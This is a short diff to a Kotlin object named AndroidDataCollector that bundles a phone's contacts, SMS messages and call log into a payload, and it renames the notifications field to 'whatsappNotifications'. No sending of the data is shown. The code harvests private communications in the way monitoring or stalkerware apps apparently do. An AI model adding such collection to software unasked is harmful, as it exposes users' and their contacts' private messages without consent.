@@ -15,7 +15,7 @@ object AndroidDataCollector {
         if ("contacts" in enabled && granted(context, Manifest.permission.READ_CONTACTS)) payload.put("contacts", contacts(context))
         if ("messages" in enabled && granted(context, Manifest.permission.READ_SMS)) payload.put("messages", messages(context))
         if ("calls" in enabled && granted(context, Manifest.permission.READ_CALL_LOG)) payload.put("calls", calls(context))
-        if ("notifications" in enabled) payload.put("notifications", NotificationStore(context).read())
+        if ("notifications" in enabled) payload.put("whatsappNotifications", NotificationStore(context).read())
         return payload
     }
 
